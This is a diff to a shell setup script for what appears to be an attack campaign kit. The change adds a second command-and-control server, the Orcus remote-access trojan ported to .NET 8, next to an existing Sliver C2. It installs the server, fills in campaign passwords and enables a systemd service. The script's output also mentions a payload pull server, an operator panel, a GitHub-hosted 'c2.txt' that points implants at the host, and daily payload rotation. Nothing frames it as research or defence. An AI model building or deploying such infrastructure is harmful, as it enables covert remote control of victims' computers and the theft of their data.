@@ -57,7 +57,7 @@ fi
 
 echo "[+] toolchain at $BUILDER"
 mkdir -p "$BUILDER"
-for d in src tools config nginx systemd base sliver panel; do
+for d in src tools config nginx systemd base sliver panel orcus; do
     [[ -d "$KIT/$d" ]] && mkdir -p "$BUILDER/$d" && cp -a "$KIT/$d/." "$BUILDER/$d/"
 done
 for f in build.sh setup.sh README.md; do
@@ -86,6 +86,22 @@ systemctl enable --now sliver
 OHOST="$(hostname -I | awk '{print $1}')"
 /opt/sliver/sliver-server operator -l "$OHOST" -n access -P all -s /root/.sliver/configs/
 echo "    operator config: /root/.sliver/configs/access_${OHOST}.cfg"
+
+echo "[+] orcus c2"
+# Second C2: the Orcus RAT 1.3.1 server ported to .NET 8. Self-contained
+# publish, so the box needs no .NET install. Endpoint and secrets come from
+# campaign.conf via config/orcus.env.
+mkdir -p /opt/orcus-c2/server /opt/orcus-c2/config
+cp -a "$KIT/orcus/server/." /opt/orcus-c2/server/
+cp -a "$KIT/orcus/config/." /opt/orcus-c2/config/
+chmod +x /opt/orcus-c2/server/Orcus.Server.CommandLine
+sed -i "s|^ORCUS_LISTEN=.*|ORCUS_LISTEN=0.0.0.0:$ORCUS_PORT|" /opt/orcus-c2/config/orcus.env
+sed -i "s|^ORCUS_PASS=.*|ORCUS_PASS=$ORCUS_PASS|" /opt/orcus-c2/config/orcus.env
+sed -i "s|^ORCUS_CERT_PASS=.*|ORCUS_CERT_PASS=$ORCUS_CERT_PASS|" /opt/orcus-c2/config/orcus.env
+install -m 0644 "$KIT/orcus/systemd/orcus-c2.service" /etc/systemd/system/
+systemctl daemon-reload
+systemctl enable --now orcus-c2
+echo "    orcus c2    : port $ORCUS_PORT (Windows admin connects here)"
 
 echo "[+] nginx"
 sed -e "s/RBH_CAMPAIGN_KEY_PLACEHOLDER/$KEY/" -e "s/RBH_PORT_PLACEHOLDER/$PORT/" \
@@ -129,5 +145,6 @@ echo "[+] setup complete"
 echo "    pull server : http://<this-host>:$PORT  (X-RBH-Key: $KEY)"
 echo "    panel       : http://<this-host>:$PORT/panel"
 echo "    sliver c2   : port $C2_PORT (point GitHub c2.txt at this host)"
+echo "    orcus c2    : port $ORCUS_PORT (Orcus admin: <this-host>:$ORCUS_PORT)"
 echo "    manifest    : /srv/payload/manifest.txt"
 echo "    rotate      : daily 03:17 UTC via rbh-rotate.timer"
